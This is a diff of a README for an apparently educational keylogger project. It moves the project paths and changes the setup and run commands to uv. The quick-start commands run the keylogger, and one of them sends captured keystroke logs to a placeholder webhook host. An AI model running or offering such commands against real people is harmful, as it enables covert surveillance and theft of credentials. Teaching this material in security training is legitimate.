@@ -93,19 +93,19 @@ This tool is for **educational and authorized security testing only**. Only use 
 ## Quick Start
 
 ```bash
-cd PROJECTS/keylogger
+cd PROJECTS/beginner/keylogger
 
 # Install dependencies
-pip install -e .
+uv sync
 
 # Run keylogger
-python keylogger.py
+uv run python src/keylogger.py
 
 # With webhook
-python keylogger.py --webhook https://your-endpoint.com/logs
+uv run python src/keylogger.py --webhook https://your-endpoint.com/logs
 
 # Custom log file
-python keylogger.py --log-file /path/to/keylog.txt
+uv run python src/keylogger.py --log-file /path/to/keylog.txt
 ```
 
 ## Configuration
@@ -240,4 +240,4 @@ class KeyEvent:
 
 ## Source Code
 
-[View on GitHub](https://github.com/CarterPerez-dev/Cybersecurity-Projects/tree/main/PROJECTS/keylogger)
+[View on GitHub](https://github.com/CarterPerez-dev/Cybersecurity-Projects/tree/main/PROJECTS/beginner/keylogger)
